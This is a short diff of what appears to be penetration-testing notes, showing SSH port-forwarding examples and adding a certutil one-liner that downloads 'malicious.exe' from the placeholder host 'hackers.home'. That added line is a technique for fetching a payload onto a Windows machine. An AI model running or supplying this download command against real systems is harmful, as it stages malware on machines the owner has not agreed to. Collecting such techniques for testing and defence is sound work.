@@ -36,5 +36,8 @@ ssh -L local_port:target_ip:target_port id@ip
 
 ssh -L 9000:10.10.10.1:80  root@10.10.10.10.10
 
+# certutil
+certutil.exe -urlcache -split -f "https://hackers.home/malicious.exe" bad.exe
+
 
 
